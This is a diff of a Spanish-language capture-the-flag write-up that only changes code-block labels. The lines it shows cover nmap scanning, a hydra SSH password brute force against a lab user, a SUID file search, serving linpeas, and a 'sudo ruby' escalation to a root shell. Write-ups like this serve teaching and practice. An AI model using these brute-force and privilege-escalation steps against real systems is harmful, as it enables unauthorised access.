@@ -25,7 +25,7 @@ Empiezo haciendo un ping a la máquina para ver el TTL y así hacerme una idea d
 
 Sigo enumerando con nmap para ver qué puertos tiene abiertos.
 `nmap -sVC vmip`
-```
+```text
 PORT   STATE SERVICE VERSION
 22/tcp open  ssh     OpenSSH 7.6p1 Ubuntu 4ubuntu0.7 (Ubuntu Linux; protocol 2.0)
 | ssh-hostkey: 
@@ -54,7 +54,7 @@ Ya que el mensaje es de Juan para Camilo diciendo que tiene algo importante.
 Así que empiezo haciendo fuerza bruta al usuario camilo.
 
 `hydra -l camilo -P /usr/share/wordlists/rockyou.txt ssh://172.17.0.2`
-```
+```text
 Hydra (https://github.com/vanhauser-thc/thc-hydra) starting at 2026-09-26 18:41:56
 [WARNING] Many SSH configurations limit the number of parallel tasks, it is recommended to reduce the tasks: use -t 4
 [DATA] max 16 tasks per 1 server, overall 16 tasks, 14344399 login tries (l:1/p:14344399), ~896525 tries per task
@@ -68,7 +68,7 @@ Hydra (https://github.com/vanhauser-thc/thc-hydra) starting at 2026-09-26 18:41:
 ### Usuario camilo
 
 Una vez con el usuario camilo empiezo ejecutando `sudo -l` para ver si podemos conseguir sudo.
-```
+```console
 $ sudo -l
 [sudo] password for camilo: 
 Sorry, user camilo may not run sudo on 0547a2728bb4.
@@ -77,7 +77,7 @@ $
 
 Veo que no puedo así que miro qué archivos hay con SUID.
 `find / -perm -4000 -type f 2>/dev/null`
-```
+```text
 /usr/bin/passwd
 /usr/bin/chfn
 /usr/bin/chsh
@@ -95,7 +95,7 @@ Son los SUID estándar así que mi siguiente paso es ejecutar linpeas.
 
 En la máquina atacante:
 
-```
+```bash
 python3 -m http.server 8000     
 Serving HTTP on 0.0.0.0 port 8000 (http://0.0.0.0:8000/) ..
 ```
@@ -123,7 +123,7 @@ Ya teniendo la contraseña de Juan tocara entrar al usuario Juan.
 
 Ya con el usuario juan vuelvo a probar `sudo -l` para ver qué puede ejecutar con sudo.
 
-```
+```console
 $ sudo -l
 Matching Defaults entries for juan on 3fa9ed8f887d:
     env_reset, mail_badpass, secure_path=/usr/local/sbin\:/usr/local/bin\:/usr/sbin\:/usr/bin\:/sbin\:/bin\:/snap/bin
@@ -136,7 +136,7 @@ User juan may run the following commands on 3fa9ed8f887d:
 Aquí veo ya algo interesante que es que podemos ejecutar ruby como cualquier usuario sin necesidad de contraseña. 
 
 Esto podemos usarlo a nuestro favor para conseguir una shell como root.
-````
+````bash
 sudo ruby -e 'exec "/bin/sh"'
 ````
 
